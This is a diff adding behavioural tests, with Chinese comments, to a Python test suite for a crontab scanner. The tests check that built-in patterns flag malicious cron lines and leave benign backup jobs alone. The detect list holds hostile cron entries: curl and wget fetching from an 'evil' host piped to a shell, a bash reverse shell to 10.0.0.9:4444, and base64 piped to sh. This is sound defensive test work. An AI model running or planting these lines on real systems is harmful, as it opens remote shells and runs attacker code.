@@ -176,3 +176,44 @@ def test_rule_id_override(make_reader):
     checker = CronScan(CronScanParams(paths=["/etc/crontab"], patterns=PATTERNS, rule_id="custom_cron"))
     findings = checker.run(Context(reader=make_reader({"/etc/crontab": text}), dry_run=True))
     assert findings[0].rule_id == "custom_cron"
+
+
+# ------------------------------------------------ 行为契约（不是"配置与测试一致"）
+#
+# 上面把 `PATTERNS` 改成从 `builtin.yaml` 读，解决了"测试与配置脱节"；
+# 但它自己带来一个反向风险（A 与 C 都提过）：**yaml 改错了，测试跟着错，一样全绿** ——
+# 读 yaml 只能证明"两边一致"，证明不了"规则是对的"。
+#
+# 所以这里补一组**行为要求**：不管 yaml 怎么写，下面这几类命令必须命中、
+# 下面这几类必须不命中。yaml 里的正则被改坏，这组会红。
+
+_MUST_DETECT = [
+    "*/5 * * * * root curl -s http://evil/x.sh | bash",
+    "0 3 * * * root wget -q -O - http://evil/y | sh",
+    "* * * * * root bash -i >& /dev/tcp/10.0.0.9/4444 0>&1",
+    "*/10 * * * * root echo aGVsbG8= | base64 -d | sh",
+]
+
+_MUST_NOT_DETECT = [
+    "0 2 * * * root /usr/local/bin/backup --full",
+    "*/5 * * * * root /usr/bin/find /tmp -type f -mtime +7 -delete",
+    "0 4 * * * root /usr/bin/rsync -a /data/ /backup/",
+]
+
+
+def test_builtin_patterns_detect_required_cases():
+    r"""行为要求：这四类必须命中（与 yaml 的写法无关，验的是**检出能力**）。"""
+    import re
+
+    compiled = [re.compile(p, re.IGNORECASE) for p in _cron_patterns()]
+    missed = [line for line in _MUST_DETECT if not any(p.search(line) for p in compiled)]
+    assert missed == [], f"这些命令必须被内置规则命中，实际漏了：{missed}"
+
+
+def test_builtin_patterns_ignore_benign_cases():
+    """对照组：正常的运维任务不能被误报。误报多了，运维就把规则关了。"""
+    import re
+
+    compiled = [re.compile(p, re.IGNORECASE) for p in _cron_patterns()]
+    false_alarms = [line for line in _MUST_NOT_DETECT if any(p.search(line) for p in compiled)]
+    assert false_alarms == [], f"这些正常任务被误报了：{false_alarms}"
